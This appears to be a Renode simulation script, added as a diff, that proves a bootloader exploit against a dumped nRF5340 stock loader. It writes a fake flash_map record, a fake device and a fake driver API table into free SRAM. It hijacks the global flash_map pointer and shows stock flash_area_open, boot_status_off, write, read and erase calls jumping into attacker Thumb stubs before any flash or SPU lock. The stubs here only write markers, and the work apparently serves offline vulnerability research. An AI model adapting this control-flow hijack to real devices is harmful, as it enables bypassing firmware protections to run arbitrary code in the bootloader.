@@ -1,0 +1,365 @@
+:name: pendant-h1-fakemap
+:description: Offline H1 proof: fake flash_map + fake device/flash API in
+:description: free SRAM makes stock flash_area_open/boot_status_off/flash_area_write/
+:description: read/erase dispatch through attacker-controlled Thumb shellcode before any
+:description: fprotect_area/SPU lock. Direct-call into stock loader (no destructive writes).
+#
+# Run from the repository root:
+#   sim/renode --disable-xwt -P -1 sim/pendant-h1-fakemap.resc
+#
+# LOCAL/OFFLINE ONLY. Loads the private stock loader dump read-only into Renode
+# MappedMemory. Never touches a device, probe, USB port, or the dump files.
+# The platform (sim/nrf5340_h1fakemap.repl) is a copy of the pre-lock harness
+# with logging, non-destructive NVMC and SPU PythonPeripherals.
+#
+# Static call chain modeled by the direct calls below (stock loader @ 0x0):
+#   bs_upload 0x3bcc
+#     -> flash_area_id_from_direct_image 0x768 (image 0 -> area 5)
+#     -> at 0x3cc4/0x3ccc: flash_area_open 0x2310(id=5, &fap)
+#          reads global flash_map ptr [0x2000211C], scans 16 x 16-byte records,
+#          compares fa_id byte @+0, loads fa_dev @+12, calls device_is_ready 0xfc34
+#            device_is_ready: state=dev+12; requires state[1]&1 == 1 and state[0] == 0
+#     -> first-frame off==0 branch at 0x3cd4..0x3ce8:
+#          fap=[sp+32], r6=[fap+8] (fa_size), bl boot_status_off 0xb5ba
+#             -> bl flash_area_align 0xcf44
+#                  dev=[fap+12]; api=[dev+8]; fn=[api+12] (get_parameters)
+#                  blx r3  <== FIRST controllable indirect PC, before fprotect_area
+#
+# After that the same upload path uses:
+#   flash_area_get_sector 0xb3ec -> 0xd60a/0xd5a8 -> api+16 (page_layout)
+#   erase_range 0x3b68 -> flash_area_erase 0xcf1c -> api+8
+#   flash_area_write 0xcef2 -> api+4
+#   flash_area_read  0xcec8 -> api+0
+#
+# This script proves the fake map/device/API dispatch by direct-calling the exact
+# stock functions (same register/struct state bs_upload creates after opening area
+# 5): flash_area_open(5), then boot_status_off(fap), flash_area_write/read/erase
+# on the fake area, and observing PC enter attacker Thumb stubs in free SRAM
+# 0x2004c100.. while the SPU/loader/fprotect watchers record zero lock activity.
+
+$stock?=@dumps/flash/app_00000000-00100000.bin
+$ficr?=@dumps/flash/ficr_00ff0000-00ff1000.bin
+$uicr?=@dumps/flash/uicr_00ff8000-00ff9000.bin
+
+using sysbus
+mach create "pendant-h1-fakemap"
+machine LoadPlatformDescription @sim/nrf5340_h1fakemap.repl
+logLevel 3 sysbus
+
+sysbus LoadBinary $stock 0x0
+sysbus LoadBinary $ficr 0x00FF0000
+sysbus LoadBinary $uicr 0x00FF8000
+# Mirror our unit's UICR APPROTECT/SECUREAPPROTECT (same as dump).
+sysbus WriteDoubleWord 0x00FF8000 0x50FA50FA
+sysbus WriteDoubleWord 0x00FF801C 0x50FA50FA
+
+cpu VectorTableOffset 0x0
+
+# ---- Setup fake SRAM objects + hooks. All writes are to Renode RAM only. ----
+python """
+from Antmicro.Renode.Logging.Profiling import MemoryOperation
+cpu = monitor.Machine['sysbus.cpu']
+bus = monitor.Machine.SystemBus
+_WRITE_OPS = (MemoryOperation.MemoryWrite, MemoryOperation.MemoryIOWrite)
+_MODE_NAMES = {0: 'Ren', 1: 'Wen', 2: 'Een', 4: 'PEen'}
+
+# ---- Fake object addresses in free SRAM ----
+# Loader BSS is 0x200024d0..0x2004bf20; initial MSP is 0x2004f860. 0x2004c000+
+# is unused scratch above BSS with ~14 KiB headroom below the boot stack.
+FAKE_MAP   = 0x2004C000   # one 16-byte struct flash_area record (index 0)
+FAKE_DEV   = 0x2004C040   # 20-byte struct device (name,config,api,state,data)
+FAKE_STATE = 0x2004C060   # struct device_state: byte0 init_res=0, byte1 initialized=1
+FAKE_API   = 0x2004C080   # struct flash_driver_api: read,write,erase,get_params,get_size
+FAKE_PARAM = 0x2004C0C0   # struct flash_parameters: write_block_size=1 at +0
+MARKERS    = [0x2004C0D0, 0x2004C0D4, 0x2004C0D8, 0x2004C0DC]
+FAP_OUT    = 0x2004C0F0   # out slot for direct flash_area_open test
+PAY_GETP   = 0x2004C100   # get_parameters stub (api+12)
+PAY_READ   = 0x2004C140   # read stub (api+0)
+PAY_WRITE  = 0x2004C180   # write stub (api+4)
+PAY_ERASE  = 0x2004C1C0   # erase stub (api+8)
+SENTINEL   = 0x2007FF00   # B . loop; AddHook captures return registers
+
+# ---- State / evidence ----
+H1 = {
+    'loader_writes': 0, 'loader_first': None, 'spu_writes': [], 'nvmc_config': 0,
+    'fprotect_hits': 0, 'payload_hits': [], 'sent_hits': 0, 'events': [],
+    'sent': {'hit': False, 'r0': None, 'sp': None, 'lr': None, 'pc': None},
+}
+H1_SENT = H1['sent']
+
+def h1log(msg):
+    cpu.WarningLog('H1 ' + str(msg))
+
+def hx(v):
+    return 'None' if v is None else hex(v)
+
+def _h1_pc(c):
+    try:
+        return int(str(c.PC), 16)
+    except Exception:
+        return -1
+
+def _h1_mem(pc, op, vaddr, paddr, width, value):
+    is_write = (op == _WRITE_OPS[0] or op == _WRITE_OPS[1])
+    if not is_write:
+        return
+    pa = int(paddr)
+    if pa == 0x50039504:
+        H1['nvmc_config'] = int(value) & 0x7
+        return
+    if 0x50003000 <= pa < 0x50003C00:
+        H1['spu_writes'].append((int(pc), pa, int(width), int(value)))
+        return
+    if pa < 0x14000:
+        H1['loader_writes'] += 1
+        if H1['loader_first'] is None:
+            H1['loader_first'] = (int(pc), pa, int(width), int(value), H1['nvmc_config'])
+
+def _h1_rec_event(c, name):
+    pc = _h1_pc(c)
+    regs = [int(c.GetRegister(i).RawValue) for i in range(4)]
+    sp = int(c.GetRegister(13).RawValue)
+    lr = int(c.GetRegister(14).RawValue)
+    H1['events'].append((name, hex(pc), 'sp=' + hex(sp), 'lr=' + hex(lr),
+                         'r0=' + hex(regs[0]), 'r1=' + hex(regs[1]),
+                         'r2=' + hex(regs[2]), 'r3=' + hex(regs[3])))
+
+def _h1_rec_payload(c, slot):
+    pc = _h1_pc(c)
+    regs = [int(c.GetRegister(i).RawValue) for i in range(4)]
+    sp = int(c.GetRegister(13).RawValue)
+    lr = int(c.GetRegister(14).RawValue)
+    H1['payload_hits'].append((slot, hex(pc), 'lr=' + hex(lr), 'sp=' + hex(sp),
+                               'r0=' + hex(regs[0]), 'r1=' + hex(regs[1]),
+                               'r2=' + hex(regs[2]), 'r3=' + hex(regs[3])))
+
+# Watched stock entry addresses (trace recorded inside the bounded step loop;
+# no CPU.AddHook is registered at function entries so PC redirect after a test is
+# never blocked by a stale hook at the target address).
+STOCK_WATCH = {
+    0x2310: 'flash_area_open(0x2310)',
+    0xFC34: 'device_is_ready(0xfc34)',
+    0xB5BA: 'boot_status_off(0xb5ba)',
+    0xCF44: 'flash_area_align(0xcf44)',
+    0xCEF2: 'flash_area_write(0xcef2)',
+    0xCEC8: 'flash_area_read(0xcec8)',
+    0xCF1C: 'flash_area_erase(0xcf1c)',
+    0x7864: 'fprotect_area(0x7864)',
+}
+PAY_WATCH = {
+    PAY_GETP: 'get_parameters/api+12',
+    PAY_READ: 'read/api+0',
+    PAY_WRITE: 'write/api+4',
+    PAY_ERASE: 'erase/api+8',
+}
+
+def wr32(addr, val):
+    bus.WriteDoubleWord(addr, int(val) & 0xFFFFFFFF)
+
+def rd32(addr):
+    return int(bus.ReadDoubleWord(addr)) & 0xFFFFFFFF
+
+# ---- Write fake structures (models net-core writes to app SRAM) ----
+# fake struct flash_area record 0: id=5, off=0x14000, size=0xEC000, dev=FAKE_DEV
+wr32(FAKE_MAP + 0, 0x00000005)
+wr32(FAKE_MAP + 4, 0x00014000)
+wr32(FAKE_MAP + 8, 0x000EC000)
+wr32(FAKE_MAP + 12, FAKE_DEV)
+# fake struct device: name, config, api, state, data
+wr32(FAKE_DEV + 0, 0)
+wr32(FAKE_DEV + 4, 0)
+wr32(FAKE_DEV + 8, FAKE_API)
+wr32(FAKE_DEV + 12, FAKE_STATE)
+wr32(FAKE_DEV + 16, 0)
+# fake device_state: init_res=0x00, initialized=0x01 (word little-endian 0x00000100)
+wr32(FAKE_STATE, 0x00000100)
+# fake flash_driver_api pointer table
+wr32(FAKE_API + 0, PAY_READ | 1)
+wr32(FAKE_API + 4, PAY_WRITE | 1)
+wr32(FAKE_API + 8, PAY_ERASE | 1)
+wr32(FAKE_API + 12, PAY_GETP | 1)
+wr32(FAKE_API + 16, PAY_READ | 1)   # page_layout (not called in these direct tests)
+# Stock build flash_driver_api uses 5 function pointers (read,write,erase,
+# get_parameters,page_layout): offsets +0,+4,+8,+12,+16. No get_size slot here.
+# fake flash_parameters: write_block_size=1 at +0, flags=0 at +4
+wr32(FAKE_PARAM + 0, 1)
+wr32(FAKE_PARAM + 4, 0)
+for a in MARKERS + [FAP_OUT, 0x2004C0E0]:
+    wr32(a, 0)
+
+# ---- Write tiny Thumb stubs (each writes a marker, returns pointer to params) ----
+# Common stub code (20 bytes):
+#   ldr r1, =marker ; ldr r0, =FAKE_PARAM ; movs r3,#marker_val ; str r3,[r1] ; bx lr
+#   .word marker_addr ; .word FAKE_PARAM
+# Words per stub: [0x48034902, 0x600b23xx, 0x00004770, marker_addr, 0x2004c0c0]
+def put_stub(addr, marker_val, marker_addr):
+    words = [0x48034902, 0x600b2300 | (marker_val & 0xFF), 0x00004770, marker_addr, FAKE_PARAM]
+    for i, w in enumerate(words):
+        wr32(addr + 4 * i, w)
+
+put_stub(PAY_GETP, 0x45, 0x2004C0DC)   # get_params stub writes marker 0x45 @0x2004c0dc
+put_stub(PAY_READ, 0x42, 0x2004C0D0)   # read stub writes marker 0x42 @0x2004c0d0
+put_stub(PAY_WRITE, 0x43, 0x2004C0D4)  # write stub writes marker 0x43 @0x2004c0d4
+put_stub(PAY_ERASE, 0x44, 0x2004C0D8)  # erase stub writes marker 0x44 @0x2004c0d8
+
+# Sentinel: B . loop. Hook captures return values (PC return uses Thumb bit odd).
+wr32(SENTINEL, 0xBF00E7FE)
+
+# ---- Hijack the global flash_map pointer (RAM global, was NULL in fresh RAM) ----
+h1log('pre-hijack flash_map_ptr=' + hex(rd32(0x2000211C)) + ' table_count=' + str(rd32(0x109A4)))
+wr32(0x2000211C, FAKE_MAP)
+h1log('post-hijack flash_map_ptr=' + hex(rd32(0x2000211C)) + ' expected=' + hex(FAKE_MAP) + ' table_count=' + str(rd32(0x109A4)))
+h1log('fake area5 record: id=' + str(rd32(FAKE_MAP) & 0xFF) + ' off=' + hex(rd32(FAKE_MAP + 4)) + ' size=' + hex(rd32(FAKE_MAP + 8)) + ' dev=' + hex(rd32(FAKE_MAP + 12)))
+h1log('fake device: api=' + hex(rd32(FAKE_DEV + 8)) + ' state=' + hex(rd32(FAKE_DEV + 12)) + ' state_word=' + hex(rd32(FAKE_STATE)) + ' ready_check state[1]&1=' + str(rd32(FAKE_STATE) >> 8 & 1) + ' state[0]=' + str(rd32(FAKE_STATE) & 0xFF))
+h1log('fake api: read=' + hex(rd32(FAKE_API + 0)) + ' write=' + hex(rd32(FAKE_API + 4)) + ' erase=' + hex(rd32(FAKE_API + 8)) + ' get_parameters=' + hex(rd32(FAKE_API + 12)) + ' page_layout=' + hex(rd32(FAKE_API + 16)))
+h1log('payload stubs installed: get_params=' + hex(PAY_GETP) + ' read=' + hex(PAY_READ) + ' write=' + hex(PAY_WRITE) + ' erase=' + hex(PAY_ERASE) + ' sentinel=' + hex(SENTINEL))
+
+# ---- Install CPU memory-access watchpoint (SPU/loader/NVMC writes) ----
+cpu.SetHookAtMemoryAccess(_h1_mem)
+h1log('watchers installed: stock-path entry trace + 4 payload stubs + fprotect_area + sentinel in bounded step loop; memory watch SPU/loader/NVMC active')
+
+def h1_step_to_sentinel(tag, max_steps=4000):
+    H1_SENT['hit'] = False
+    H1_SENT['r0'] = None
+    H1_SENT['sp'] = None
+    H1_SENT['lr'] = None
+    H1_SENT['pc'] = None
+    n = 0
+    t10 = []
+    last_pc = -1
+    while n < max_steps:
+        pc = _h1_pc(cpu)
+        if n < 10:
+            t10.append(hex(pc))
+        if pc == SENTINEL:
+            H1['sent_hits'] += 1
+            H1_SENT['hit'] = True
+            H1_SENT['r0'] = int(cpu.GetRegister(0).RawValue)
+            H1_SENT['sp'] = int(cpu.GetRegister(13).RawValue)
+            H1_SENT['lr'] = int(cpu.GetRegister(14).RawValue)
+            H1_SENT['pc'] = pc
+            break
+        if pc != last_pc:
+            if pc in STOCK_WATCH:
+                name = STOCK_WATCH[pc]
+                _h1_rec_event(cpu, name)
+                if pc == 0x7864:
+                    H1['fprotect_hits'] += 1
+            if pc in PAY_WATCH:
+                _h1_rec_payload(cpu, PAY_WATCH[pc])
+        last_pc = pc
+        cpu.Step(1)
+        n += 1
+    r0s = 'None' if H1_SENT['r0'] is None else hex(H1_SENT['r0'])
+    sps = 'None' if H1_SENT['sp'] is None else hex(H1_SENT['sp'])
+    lrs = 'None' if H1_SENT['lr'] is None else hex(H1_SENT['lr'])
+    pcs = 'None' if H1_SENT['pc'] is None else hex(H1_SENT['pc'])
+    h1log(tag + ' steps=' + str(n) + ' sentinel-hit=' + str(H1_SENT['hit']) + ' r0=' + r0s + ' sp=' + sps + ' lr=' + lrs + ' pc=' + pcs)
+    h1log(tag + ' first10pcs=' + ','.join(t10) + ' evcount=' + str(len(H1['events'])))
+    if not H1_SENT['hit']:
+        h1log(tag + ' NO-SENTINEL curpc=' + hex(_h1_pc(cpu)) + ' rawpc=' + str(cpu.GetRegister(15).RawValue) + ' events=' + str(H1['events'][-8:]) + ' payloads=' + str(H1['payload_hits'][-4:]))
+    return n
+
+# ---- Test 0: device_is_ready rejects state[1].bit0=0 (no payload) ----
+h1log('test0-negative-device-ready setup state_word=0x00000000 fap_out=0xdeadbeef')
+wr32(FAKE_STATE, 0x00000000)
+wr32(FAP_OUT, 0xDEADBEEF)
+"""
+cpu SetRegister 13 0x2004F860
+cpu SetRegister 14 0x2007FF01
+cpu SetRegister 0 0x5
+cpu SetRegister 1 0x2004C0F0
+cpu PC 0x2311
+python """
+n_before = len(H1['payload_hits'])
+h1_step_to_sentinel('test0-negative-open')
+h1log('test0-negative-open result r0=' + hx(H1_SENT['r0']) + ' expected=0xffffffed(-ENODEV) fap_out=' + hex(rd32(FAP_OUT)) + ' payload_hit_delta=' + str(len(H1['payload_hits']) - n_before))
+# Restore device-ready state for positive tests
+wr32(FAKE_STATE, 0x00000100)
+h1log('state restored to 0x00000100')
+"""
+
+# ---- Test 1: flash_area_open(5, &fap) with fake map succeeds, fap=fake record ----
+cpu SetRegister 13 0x2004F860
+cpu SetRegister 14 0x2007FF01
+cpu SetRegister 0 0x5
+cpu SetRegister 1 0x2004C0F0
+cpu PC 0x2311
+python """
+h1_step_to_sentinel('test1-flash_area_open(5)')
+h1log('test1 result r0=' + hx(H1_SENT['r0']) + ' expected=0 fap_out=' + hex(rd32(FAP_OUT)) + ' expected_fap=' + hex(FAKE_MAP))
+"""
+
+# ---- Test 2: boot_status_off(fap) == exact bs_upload 0x3ce8 call ----
+# Calls flash_area_align -> dev->api[+12] (get_parameters) -> payload stub -> returns
+# fake flash_parameters {write_block_size=1}; result = fa_size - 0x30 - 0x300*1.
+cpu SetRegister 13 0x2004F860
+cpu SetRegister 14 0x2007FF01
+cpu SetRegister 0 0x2004C000
+cpu PC 0xB5BB
+python """
+n_before = len(H1['payload_hits'])
+h1_step_to_sentinel('test2-boot_status_off')
+expected_status = 0xEC000 - 0x30 - 0x300 * 1
+h1log('test2 result r0=' + hx(H1_SENT['r0']) + ' expected_status_off=' + hex(expected_status) + ' match=' + str(H1_SENT['r0'] == expected_status) + ' get_params_payload_hits=' + str(len(H1['payload_hits']) - n_before) + ' marker_get_params=' + hex(rd32(0x2004C0DC)) + ' expected_marker=0x45')
+"""
+
+# ---- Test 3: flash_area_write(fap, 0, src, 4) -> api[+4] stub ----
+cpu SetRegister 13 0x2004F860
+cpu SetRegister 14 0x2007FF01
+cpu SetRegister 0 0x2004C000
+cpu SetRegister 1 0x0
+cpu SetRegister 2 0x2004C0F8
+cpu SetRegister 3 0x4
+cpu PC 0xCEF3
+python """
+n_before = len(H1['payload_hits'])
+h1_step_to_sentinel('test3-flash_area_write')
+h1log('test3 result sentinel-hit=' + str(H1_SENT['hit']) + ' write_payload_hits=' + str(len(H1['payload_hits']) - n_before) + ' marker_write=' + hex(rd32(0x2004C0D4)) + ' expected_marker=0x43')
+"""
+
+# ---- Test 4: flash_area_read(fap, 0, dst, 4) -> api[+0] stub ----
+cpu SetRegister 13 0x2004F860
+cpu SetRegister 14 0x2007FF01
+cpu SetRegister 0 0x2004C000
+cpu SetRegister 1 0x0
+cpu SetRegister 2 0x2004C0F8
+cpu SetRegister 3 0x4
+cpu PC 0xCEC9
+python """
+n_before = len(H1['payload_hits'])
+h1_step_to_sentinel('test4-flash_area_read')
+h1log('test4 result sentinel-hit=' + str(H1_SENT['hit']) + ' read_payload_hits=' + str(len(H1['payload_hits']) - n_before) + ' marker_read=' + hex(rd32(0x2004C0D0)) + ' expected_marker=0x42')
+"""
+
+# ---- Test 5: flash_area_erase(fap, 0, 4) -> api[+8] stub ----
+cpu SetRegister 13 0x2004F860
+cpu SetRegister 14 0x2007FF01
+cpu SetRegister 0 0x2004C000
+cpu SetRegister 1 0x0
+cpu SetRegister 2 0x4
+cpu PC 0xCF1D
+python """
+n_before = len(H1['payload_hits'])
+h1_step_to_sentinel('test5-flash_area_erase')
+h1log('test5 result sentinel-hit=' + str(H1_SENT['hit']) + ' erase_payload_hits=' + str(len(H1['payload_hits']) - n_before) + ' marker_erase=' + hex(rd32(0x2004C0D8)) + ' expected_marker=0x44')
+"""
+
+# ---- Summary ----
+python """
+h1log('payload-hits-total=' + str(len(H1['payload_hits'])))
+for ev in H1['events']:
+    h1log('trace ' + ' '.join([str(x) for x in ev]))
+for ph in H1['payload_hits']:
+    h1log('payload-hit ' + ' '.join([str(x) for x in ph]))
+h1log('lock-status fprotect_hits=' + str(H1['fprotect_hits']) + ' spu_writes=' + str(len(H1['spu_writes'])) + ' loader_writes=' + str(H1['loader_writes']) + ' first=' + str(H1['loader_first']) + ' nvmc_config=' + hex(H1['nvmc_config']))
+ok = (H1_SENT['hit'] and len(H1['payload_hits']) == 4 and
+      rd32(FAP_OUT) == FAKE_MAP and
+      rd32(0x2004C0D0) == 0x42 and rd32(0x2004C0D4) == 0x43 and
+      rd32(0x2004C0D8) == 0x44 and rd32(0x2004C0DC) == 0x45 and
+      H1['fprotect_hits'] == 0 and len(H1['spu_writes']) == 0 and H1['loader_writes'] == 0)
+slots = [p[0] for p in H1['payload_hits']]
+h1log('summary open_fap=' + hex(rd32(FAP_OUT)) + ' markers=' + hex(rd32(0x2004C0D0)) + '/' + hex(rd32(0x2004C0D4)) + '/' + hex(rd32(0x2004C0D8)) + '/' + hex(rd32(0x2004C0DC)) + ' slots=' + str(slots))
+h1log('H1-FAKEMAP-RESULT=' + ('PASS' if ok else 'FAIL'))
+"""
+quit
